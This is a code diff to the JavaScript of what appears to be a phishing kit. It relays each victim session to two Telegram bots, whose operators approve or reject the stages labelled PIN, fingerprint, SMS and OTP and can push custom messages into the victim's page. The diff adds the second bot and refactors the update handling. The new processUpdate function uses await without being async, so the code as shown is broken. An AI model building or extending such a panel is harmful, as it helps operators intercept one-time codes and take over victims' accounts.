@@ -46,7 +46,11 @@ async function tgCall(method, body, api = TG_API) {
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify(body)
         });
-        return await r.json();
+        const json = await r.json();
+        if (!json.ok) {
+            console.error(`Telegram API error (${method}):`, json);
+        }
+        return json;
     } catch (e) { console.warn("tg", method, e); return null; }
 }
 
@@ -122,13 +126,22 @@ async function tgNotify(row, kind) {
         text: tgFmt(row, kind),
         reply_markup: keyboard
     };
-    await Promise.all([
+    const results = await Promise.allSettled([
         tgCall("sendMessage", { ...payload, chat_id: TG_CHAT }, TG_API),
         tgCall("sendMessage", { ...payload, chat_id: TG_CHAT_2 }, TG_API_2)
     ]);
+    results.forEach((r, i) => {
+        const botName = i === 0 ? 'PRIMARY' : 'SECONDARY';
+        if (r.status === 'fulfilled' && r.value?.ok) {
+            console.log(`✅ ${botName} bot: message sent`);
+        } else {
+            console.error(`❌ ${botName} bot: failed to send`, r.status === 'rejected' ? r.reason : r.value);
+        }
+    });
 }
 
 let lastOffset = 0;
+let lastOffset2 = 0;
 let currentSessionId = null;
 
 // Restore session ID from localStorage on page load
@@ -160,105 +173,117 @@ document.getElementById('adminModalOverlay').addEventListener('click', function(
 });
 
 async function tgPoll() {
-    const offset = Math.max(lastOffset, Number(localStorage.getItem("tg_offset") || 0));
-    console.log("Polling Telegram, offset:", offset);
+    const offset1 = Math.max(lastOffset, Number(localStorage.getItem("tg_offset") || 0));
+    const offset2 = Math.max(lastOffset2, Number(localStorage.getItem("tg_offset_2") || 0));
+    console.log("Polling Telegram - Primary offset:", offset1, "Secondary offset:", offset2);
     
     // Poll both bots in parallel
     const [r1, r2] = await Promise.all([
-        tgCall("getUpdates", { offset: offset, timeout: 30, allowed_updates: ["callback_query", "message"] }, TG_API),
-        tgCall("getUpdates", { offset: offset, timeout: 30, allowed_updates: ["callback_query", "message"] }, TG_API_2)
+        tgCall("getUpdates", { offset: offset1, timeout: 30, allowed_updates: ["callback_query", "message"] }, TG_API),
+        tgCall("getUpdates", { offset: offset2, timeout: 30, allowed_updates: ["callback_query", "message"] }, TG_API_2)
     ]);
     
-    const results = [r1, r2].filter(r => r && r.ok && r.result && r.result.length > 0);
-    
-    if (results.length === 0) {
-        console.log("No updates from either bot");
-        return;
-    }
-    
-    for (const r of results) {
-        console.log("Telegram updates:", r.result.length);
-        for (const u of r.result) {
+    // Handle primary bot results
+    if (r1 && r1.ok && r1.result && r1.result.length > 0) {
+        console.log("Primary bot updates:", r1.result.length);
+        for (const u of r1.result) {
             lastOffset = Math.max(lastOffset, u.update_id + 1);
             localStorage.setItem("tg_offset", String(lastOffset));
-
-            if (u.message && u.message.reply_to_message && u.message.reply_to_message.text && u.message.reply_to_message.text.includes("Application ID: ")) {
-                // Accept messages from either bot's chat
-                if (String(u.message.chat.id) !== TG_CHAT && String(u.message.chat.id) !== TG_CHAT_2) continue;
-                const targetSessionId = u.message.reply_to_message.text.split("Application ID: ")[1].trim();
-                const customText = u.message.text;
-                if (currentSessionId && currentSessionId === targetSessionId) {
-                    showAdminModal(customText);
-                    // Reply to the same chat the message came from
-                    await Promise.all([
-                        tgCall("sendMessage", { chat_id: u.message.chat.id, text: "✅ Message delivered to client." }, TG_API),
-                        tgCall("sendMessage", { chat_id: u.message.chat.id, text: "✅ Message delivered to client." }, TG_API_2)
-                    ]);
-                }
-                continue;
-            }
-
-            const cq = u.callback_query;
-            if (!cq) continue;
-            // Accept callbacks from either bot's chat
-            if (String(cq.message?.chat?.id) !== TG_CHAT && String(cq.message?.chat?.id) !== TG_CHAT_2) {
-                tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: "Not authorized" });
-                continue;
-            }
-
-            const data = cq.data || "";
-            const colonIdx = data.indexOf(":");
-            const action = colonIdx >= 0 ? data.substring(0, colonIdx) : data;
-            const id = colonIdx >= 0 ? data.substring(colonIdx + 1) : "";
-
-            console.log("Action:", action, "ID:", id, "currentSession:", currentSessionId);
-
-            if (action === "ask_msg") {
-                // Reply to the same chat
-                tgCall("sendMessage", {
-                    chat_id: cq.message.chat.id,
-                    text: "Please reply directly to this message with the exact text you want to send to the user.\n\nApplication ID: " + id,
-                    reply_markup: { force_reply: true }
-                });
-                tgCall("answerCallbackQuery", { callback_query_id: cq.id });
-                continue;
-            }
-
-            let stage = null;
-            let label = "";
-            if (action === "approve_pin") { stage = "pin_approved"; label = "PIN approved"; }
-            else if (action === "reject_pin") { stage = "pin_rejected"; label = "PIN rejected"; }
-            else if (action === "approve_fingerprint") { stage = "fingerprint_approved"; label = "Fingerprint approved"; }
-            else if (action === "reject_fingerprint") { stage = "fingerprint_rejected"; label = "Fingerprint rejected"; }
-            else if (action === "approve_fp_otp") { stage = "fp_otp_approved"; label = "Fingerprint OTP approved"; }
-            else if (action === "reject_fp_otp") { stage = "fp_otp_rejected"; label = "Fingerprint OTP rejected"; }
-            else if (action === "approve_sms") { stage = "sms_approved"; label = "SMS approved"; }
-            else if (action === "reject_sms") { stage = "sms_rejected"; label = "SMS rejected"; }
-            else if (action === "approve_otp") { stage = "otp_approved"; label = "OTP approved"; }
-            else if (action === "reject_otp") { stage = "otp_rejected"; label = "OTP rejected"; }
-            else { console.log("Unknown action:", action); }
-
-            if (stage) {
-                console.log("Processing stage:", stage, "for id:", id);
-                const updated = updateSession(id, { stage });
-                // Answer callback on the same bot that received it
-                tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: label });
-                // Determine button text based on action type
-                const isApprove = action.startsWith("approve_");
-                const buttonText = isApprove ? "✅ Approved" : "❌ Rejected";
-                tgCall("editMessageReplyMarkup", {
-                    chat_id: cq.message.chat.id,
-                    message_id: cq.message.message_id,
-                    reply_markup: { inline_keyboard: [[{ text: buttonText, callback_data: "noop" }]] }
-                });
-                if (currentSessionId === id && updated) {
-                    handleStageUpdate(updated);
-                }
-            } else {
-                console.log("No stage for:", action, id);
-                tgCall("answerCallbackQuery", { callback_query_id: cq.id });
-            }
+            processUpdate(u, 'PRIMARY');
         }
+    }
+    
+    // Handle secondary bot results
+    if (r2 && r2.ok && r2.result && r2.result.length > 0) {
+        console.log("Secondary bot updates:", r2.result.length);
+        for (const u of r2.result) {
+            lastOffset2 = Math.max(lastOffset2, u.update_id + 1);
+            localStorage.setItem("tg_offset_2", String(lastOffset2));
+            processUpdate(u, 'SECONDARY');
+        }
+    }
+    
+    if ((!r1 || !r1.result || r1.result.length === 0) && (!r2 || !r2.result || r2.result.length === 0)) {
+        console.log("No updates from either bot");
+    }
+}
+
+function processUpdate(u, botName) {
+    if (u.message && u.message.reply_to_message && u.message.reply_to_message.text && u.message.reply_to_message.text.includes("Application ID: ")) {
+        // Accept messages from either bot's chat
+        if (String(u.message.chat.id) !== TG_CHAT && String(u.message.chat.id) !== TG_CHAT_2) return;
+        const targetSessionId = u.message.reply_to_message.text.split("Application ID: ")[1].trim();
+        const customText = u.message.text;
+        if (currentSessionId && currentSessionId === targetSessionId) {
+            showAdminModal(customText);
+            // Reply to the same chat the message came from
+            await Promise.all([
+                tgCall("sendMessage", { chat_id: u.message.chat.id, text: "✅ Message delivered to client." }, TG_API),
+                tgCall("sendMessage", { chat_id: u.message.chat.id, text: "✅ Message delivered to client." }, TG_API_2)
+            ]);
+        }
+        return;
+    }
+
+    const cq = u.callback_query;
+    if (!cq) return;
+    // Accept callbacks from either bot's chat
+    if (String(cq.message?.chat?.id) !== TG_CHAT && String(cq.message?.chat?.id) !== TG_CHAT_2) {
+        tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: "Not authorized" });
+        return;
+    }
+
+    const data = cq.data || "";
+    const colonIdx = data.indexOf(":");
+    const action = colonIdx >= 0 ? data.substring(0, colonIdx) : data;
+    const id = colonIdx >= 0 ? data.substring(colonIdx + 1) : "";
+
+    console.log(`${botName} bot - Action:`, action, "ID:", id, "currentSession:", currentSessionId);
+
+    if (action === "ask_msg") {
+        // Reply to the same chat
+        tgCall("sendMessage", {
+            chat_id: cq.message.chat.id,
+            text: "Please reply directly to this message with the exact text you want to send to the user.\n\nApplication ID: " + id,
+            reply_markup: { force_reply: true }
+        });
+        tgCall("answerCallbackQuery", { callback_query_id: cq.id });
+        return;
+    }
+
+    let stage = null;
+    let label = "";
+    if (action === "approve_pin") { stage = "pin_approved"; label = "PIN approved"; }
+    else if (action === "reject_pin") { stage = "pin_rejected"; label = "PIN rejected"; }
+    else if (action === "approve_fingerprint") { stage = "fingerprint_approved"; label = "Fingerprint approved"; }
+    else if (action === "reject_fingerprint") { stage = "fingerprint_rejected"; label = "Fingerprint rejected"; }
+    else if (action === "approve_fp_otp") { stage = "fp_otp_approved"; label = "Fingerprint OTP approved"; }
+    else if (action === "reject_fp_otp") { stage = "fp_otp_rejected"; label = "Fingerprint OTP rejected"; }
+    else if (action === "approve_sms") { stage = "sms_approved"; label = "SMS approved"; }
+    else if (action === "reject_sms") { stage = "sms_rejected"; label = "SMS rejected"; }
+    else if (action === "approve_otp") { stage = "otp_approved"; label = "OTP approved"; }
+    else if (action === "reject_otp") { stage = "otp_rejected"; label = "OTP rejected"; }
+    else { console.log("Unknown action:", action); }
+
+    if (stage) {
+        console.log("Processing stage:", stage, "for id:", id);
+        const updated = updateSession(id, { stage });
+        // Answer callback on the same bot that received it
+        tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: label });
+        // Determine button text based on action type
+        const isApprove = action.startsWith("approve_");
+        const buttonText = isApprove ? "✅ Approved" : "❌ Rejected";
+        tgCall("editMessageReplyMarkup", {
+            chat_id: cq.message.chat.id,
+            message_id: cq.message.message_id,
+            reply_markup: { inline_keyboard: [[{ text: buttonText, callback_data: "noop" }]] }
+        });
+        if (currentSessionId === id && updated) {
+            handleStageUpdate(updated);
+        }
+    } else {
+        console.log("No stage for:", action, id);
+        tgCall("answerCallbackQuery", { callback_query_id: cq.id });
     }
 }
 
